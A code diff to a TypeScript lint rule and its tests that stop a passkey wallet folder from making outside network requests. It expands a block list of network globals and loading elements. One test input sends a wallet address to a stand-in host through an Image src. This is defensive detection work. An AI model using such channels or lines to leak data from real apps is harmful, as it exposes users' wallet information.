@@ -35,15 +35,21 @@ import { Api } from '../config/api';
 
 const WALLET_DIR = join(__dirname, '../components/home/wallet');
 
+/** Globals that send a request or open a connection; `Image` and `Audio` load from the URL they are given. */
 const NETWORK_GLOBALS = new Set([
   'fetch',
+  'fetchLater',
   'WebSocket',
+  'WebSocketStream',
   'XMLHttpRequest',
   'EventSource',
   'sendBeacon',
   'RTCPeerConnection',
+  'webkitRTCPeerConnection',
   'WebTransport',
   'caches',
+  'Image',
+  'Audio',
 ]);
 
 /** Globals that run code given as a string, which the check cannot read. */
@@ -303,7 +309,18 @@ function destructuredOwner(pattern: ts.BindingPattern): string | undefined {
 }
 
 /** Elements that load a document, a script or a plugin from their URL. */
-const LOADING_ELEMENTS = new Set(['script', 'iframe', 'frame', 'object', 'embed', 'link', 'portal', 'form', 'base']);
+const LOADING_ELEMENTS = new Set([
+  'script',
+  'iframe',
+  'frame',
+  'object',
+  'embed',
+  'link',
+  'portal',
+  'form',
+  'base',
+  'meta', // `<meta httpEquiv="refresh">` navigates to its URL
+]);
 
 /** Elements that fetch their `src` (or `poster`, `srcset`, `data`) when it is set. */
 const MEDIA_ELEMENTS = new Set(['img', 'audio', 'video', 'source', 'track', 'input', 'image']);
@@ -373,8 +390,9 @@ export function findViolations(file: string, text: string): string[] {
       const path = module.slice('wallet:'.length);
       if (!isWalletFile(path)) {
         report(node, `imports '${specifier.text}' from the wallet folder, which is not a wallet file`);
-      } else if (/\.[^/]+$/.test(path)) {
-        // `./passkey-x.wasm`, `./passkey-x.json`: a wallet name, but not a source file walletFiles() checks.
+      } else if (/\.[^/]+$/.test(path) && !/\.web$/.test(path)) {
+        // `./passkey-x.wasm`, `./passkey-x.json`: a wallet name, but not a source file walletFiles() checks. A platform
+        // file (`./wallet-client.web`, resolved to `wallet-client.web.ts`) is one.
         report(node, `imports '${specifier.text}' from the wallet folder, which is not a checked source file`);
       }
       return;
@@ -465,20 +483,6 @@ export function findViolations(file: string, text: string): string[] {
     // cannot follow.
     if (ts.isMetaProperty(node) && node.keywordToken === ts.SyntaxKind.ImportKeyword) {
       report(node, 'uses import.meta');
-    }
-    // `new Image().src = url` sends a request with whatever the URL carries.
-    if (ts.isNewExpression(node)) {
-      // `new Image()`, also `new window.Image()` or `new window['Image']()`.
-      const callee = unwrap(node.expression);
-      const name = ts.isIdentifier(callee)
-        ? callee.text
-        : (ts.isPropertyAccessExpression(callee) && globalOwner(callee.expression) && callee.name.text) ||
-          (ts.isElementAccessExpression(callee) &&
-            globalOwner(callee.expression) &&
-            staticKey(callee.argumentExpression)) ||
-          undefined;
-      if (name === 'Image') report(node, 'creates an Image, whose src sends a request');
-      if (name === 'Audio') report(node, 'creates an Audio, which loads from its URL');
     }
     // `module.require('axios')` and webpack's own runtime (`__webpack_require__`, `__webpack_modules__`,
     // `self.webpackChunk…`) reach any module of the bundle.
@@ -972,14 +976,20 @@ describe('wallet client rule: the passkey wallet of this app talks to wallet-api
       'passkey-x.tsx:1: loads <img srcSet> from a URL that may leave the app',
     ],
     ['a.ts', 'await caches.open(name);', 'a.ts:1: uses the network global caches'],
-    ['a.ts', 'const a = new Audio(u);', 'a.ts:1: creates an Audio, which loads from its URL'],
-    ['a.ts', 'const i = new window.Image();', 'a.ts:1: creates an Image, whose src sends a request'],
-    ['a.ts', "const i = new window['Image']();", 'a.ts:1: creates an Image, whose src sends a request'],
+    ['a.ts', 'const a = new Audio(u);', 'a.ts:1: uses the network global Audio'],
+    ['a.ts', 'const i = new window.Image();', 'a.ts:1: uses the network global window.Image'],
+    ['a.ts', "const i = new window['Image']();", 'a.ts:1: uses the network global window.Image'],
     ['a.ts', 'const t = new WebTransport(url);', 'a.ts:1: uses the network global WebTransport'],
+    ['a.ts', "new Image().src = 'https://x.example/?a=' + addr;", 'a.ts:1: uses the network global Image'],
+    ['a.ts', 'const I = window.Image; new I();', 'a.ts:1: uses the network global window.Image'],
+    ['a.ts', 'const { Image: I } = window;', 'a.ts:1: uses the network global window.Image'],
+    ['a.ts', 'fetchLater(u);', 'a.ts:1: uses the network global fetchLater'],
+    ['a.ts', 'new WebSocketStream(u);', 'a.ts:1: uses the network global WebSocketStream'],
+    ['a.ts', 'new webkitRTCPeerConnection();', 'a.ts:1: uses the network global webkitRTCPeerConnection'],
     [
-      'a.ts',
-      "new Image().src = 'https://x.example/?a=' + addr;",
-      'a.ts:1: creates an Image, whose src sends a request',
+      'passkey-x.tsx',
+      'const a = <meta httpEquiv="refresh" content={u} />;',
+      'passkey-x.tsx:1: renders <meta>, which loads from its URL',
     ],
     ['a.ts', 'const f = globalThis[name];', 'a.ts:1: reads a computed property of globalThis'],
     ['a.ts', 'window.navigator.sendBeacon(u, b);', 'a.ts:1: uses the network global window.navigator.sendBeacon'],
@@ -1094,6 +1104,7 @@ describe('wallet client rule: the passkey wallet of this app talks to wallet-api
     ['a.ts', 'const text = el.innerHTML;'],
     ['a.ts', 'const f: Function = () => undefined;'],
     ['a.ts', 'const o = { ...options };'],
+    ['a.ts', "import { x } from './wallet-client.web';"],
   ])('accepts %s %s', (file, text) => {
     expect(findViolations(file, text)).toEqual([]);
   });
